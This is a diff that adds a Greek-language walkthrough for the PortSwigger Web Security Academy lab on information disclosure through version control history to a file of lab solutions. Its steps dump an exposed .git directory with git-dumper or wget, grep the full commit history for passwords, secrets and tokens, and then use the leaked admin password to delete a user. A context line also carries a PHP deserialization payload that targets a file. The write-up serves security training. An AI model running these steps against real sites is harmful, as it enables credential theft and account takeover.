@@ -395,3 +395,39 @@ O:14:"CustomTemplate":1:{s:14:"lock_file_path";s:23:"/home/carlos/morale.txt";}
 ```
 
 ---
+
+## Information disclosure
+
+### Information disclosure in version control history
+
+**Βήμα 1 — Βρες το εκτεθειμένο .git**
+Πήγαινε στο `/.git` του site και δες ότι ολόκληρος ο Git φάκελος είναι προσβάσιμος.
+```
+https://YOUR-LAB-ID.web-security-academy.net/.git/
+```
+
+**Βήμα 2 — Κατέβασε/ανακατασκεύασε το repo τοπικά**
+Με git-dumper ανακατασκευάζεις τοπικά ολόκληρο το `.git` directory (objects, refs, κλπ).
+```
+git-dumper https://YOUR-LAB-ID.web-security-academy.net/.git/ ./dumped-repo
+```
+Εναλλακτικά (official solution), απλό mirror με wget:
+```
+wget -r https://YOUR-LAB-ID.web-security-academy.net/.git/
+```
+
+**Βήμα 3 — Μπες μέσα και ψάξε το ιστορικό**
+Δες όλα τα commits (ακόμα κι αυτά που δεν υπάρχουν πια στο HEAD).
+```
+cd dumped-repo
+git log --all --oneline
+```
+
+**Βήμα 4 — Ψάξε για ευαίσθητα δεδομένα σε ΟΛΟ το ιστορικό**
+Το `-p` δείχνει το πλήρες diff κάθε commit — έτσι βλέπεις ό,τι προστέθηκε/αφαιρέθηκε ποτέ. Εδώ υπάρχει commit "Remove admin password from config" όπου ο hard-coded κωδικός φαίνεται ακόμα στο diff του `admin.conf`.
+```
+git log -p --all | grep -i "password\|secret\|api_key\|token"
+```
+Μετά κάνε login ως administrator με τον leaked κωδικό και διέγραψε τον carlos.
+
+---
